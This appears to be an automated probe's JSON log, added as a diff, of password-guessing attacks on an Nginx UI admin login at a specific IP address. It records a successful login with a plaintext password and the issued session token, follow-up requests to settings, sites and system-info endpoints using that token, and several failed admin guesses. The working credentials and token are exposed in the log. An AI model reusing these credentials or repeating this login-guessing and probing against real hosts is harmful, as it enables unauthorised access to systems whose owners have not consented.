@@ -1,0 +1,90 @@
+{
+ "intent": "i23984",
+ "phase": "probe4",
+ "target": "4.240.92.88",
+ "checked_at": "2026-12-15T03:21:21.375300Z",
+ "sink": "68292f52-1aa8-46c9-afc5-bff873d8289e",
+ "lfi": {},
+ "raw": {},
+ "nginx_login": {
+  "public_key": "-----BEGIN RSA PUBLIC KEY-----\nMIIBCgKCAQEAtmjfynh/0NY4V8pG2pAndl34+uE1+t+TqJywd6MvqXgADyXM5Swy\n3NaIRFyPyVnIJPFeKLfd63AVxPGcX8MZONqZu9FiHh45zDnWRjBbEqDuc0qFUn5g\nx0AGbh46wr400jt1FVmhgxInvQbAEbfgFk9D/PdH3Qj3m2lndRU8bRSQtDOk/b6H\nhlUu9ZYkcM5lJlz3/54Q0RIWNoSxAlIQzKgOFW0C97Bryo0odlBWkA/uBDcO1jCc\nHvDEp3qbmbBGbbUQ2KxYHktQvOALBDQI+EG+1Xzhr/Y6JtFEqE5E4PQXlBdeAxkE\nC5H2yfTMsj2zFDjQICw+n0j9cnNTU2PPBQIDAQAB\n-----END RSA PUBLIC KEY-----\n",
+  "attempts": [
+   {
+    "name": "infyu",
+    "password": "Infyu@123",
+    "resp": {
+     "status": "HTTP/1.1 200 OK",
+     "body": "{\"message\":\"ok\",\"code\":200,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiaW5meXUiLCJ1c2VyX2lkIjoxLCJpc3MiOiJOZ2lueCBVSSIsInN1YiI6ImluZnl1IiwiZXhwIjoxNzk3MzkxMjgyLCJuYmYiOjE3OTczMDQ4ODIsImlhdCI6MTc5NzMwNDg4MiwianRpIjoiMSJ9.M9Uk0Ybt92eozlG0mRGE5t2GZTboIPLrn75f_XIvQ34\"}",
+     "headers": {
+      "content-type": "application/json; charset=utf-8",
+      "date": "Tue, 15 Dec 2026 03:21:22 GMT",
+      "content-length": "279",
+      "connection": "close"
+     }
+    },
+    "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiaW5meXUiLCJ1c2VyX2lkIjoxLCJpc3MiOiJOZ2lueCBVSSIsInN1YiI6ImluZnl1IiwiZXhwIjoxNzk3MzkxMjgyLCJuYmYiOjE3OTczMDQ4ODIsImlhdCI6MTc5NzMwNDg4MiwianRpIjoiMSJ9.M9Uk0Ybt92eozlG0mRGE5t2GZTboIPLrn75f_XIvQ34",
+    "authed": {
+     "/api/settings": {
+      "status": "HTTP/1.1 403 Forbidden",
+      "body": "{\"message\":\"Authorization failed\"}"
+     },
+     "/api/sites": {
+      "status": "HTTP/1.1 403 Forbidden",
+      "body": "{\"message\":\"Authorization failed\"}"
+     },
+     "/api/system/info": {
+      "status": "HTTP/1.1 404 Not Found",
+      "body": "{\"message\":\"not found\"}"
+     }
+    }
+   },
+   {
+    "name": "admin",
+    "password": "Infyu@123",
+    "resp": {
+     "status": "HTTP/1.1 403 Forbidden",
+     "body": "{\"scope\":\"user\",\"code\":40301,\"message\":\"password incorrect\"}",
+     "headers": {
+      "content-type": "application/json; charset=utf-8",
+      "date": "Tue, 15 Dec 2026 03:21:29 GMT",
+      "content-length": "60",
+      "connection": "close"
+     }
+    }
+   },
+   {
+    "name": "admin",
+    "password": "admin",
+    "resp": {
+     "status": "HTTP/1.1 403 Forbidden",
+     "body": "{\"scope\":\"user\",\"code\":40301,\"message\":\"password incorrect\"}",
+     "headers": {
+      "content-type": "application/json; charset=utf-8",
+      "date": "Tue, 15 Dec 2026 03:21:31 GMT",
+      "content-length": "60",
+      "connection": "close"
+     }
+    }
+   },
+   {
+    "name": "admin",
+    "password": "Infyuadmin@963",
+    "resp": {
+     "status": "HTTP/1.1 403 Forbidden",
+     "body": "{\"scope\":\"user\",\"code\":40301,\"message\":\"password incorrect\"}",
+     "headers": {
+      "content-type": "application/json; charset=utf-8",
+      "date": "Tue, 15 Dec 2026 03:21:35 GMT",
+      "content-length": "60",
+      "connection": "close"
+     }
+    }
+   }
+  ],
+  "public_key_resp": {
+   "status": "HTTP/1.1 200 OK",
+   "body": "{\"public_key\":\"-----BEGIN RSA PUBLIC KEY-----\\nMIIBCgKCAQEAtmjfynh/0NY4V8pG2pAndl34+uE1+t+TqJywd6MvqXgADyXM5Swy\\n3NaIRFyPyVnIJPFeKLfd63AVxPGcX8MZONqZu9FiHh45zDnWRjBbEqDuc0qFUn5g\\nx0AGbh46wr400jt1FVmhgxInvQbAEbfgFk9D/PdH3Qj3m2lndRU8bRSQtDOk/b6H\\nhlUu9ZYkcM5lJlz3/54Q0RIWNoSxAlIQzKgOFW0C97Bryo0odlBWkA/uBDcO1jCc\\nHvDEp3qbmbBGbbUQ2KxYHktQvOALBDQI+EG+1Xzhr/Y6JtFEqE5E4PQXlBdeAxkE\\nC5H2yfTMsj2zFDjQICw+n0j9cnNTU2PPBQIDAQAB\\n-----END RSA PUBLIC KEY-----\\n\"}"
+  }
+ },
+ "errors": []
+}
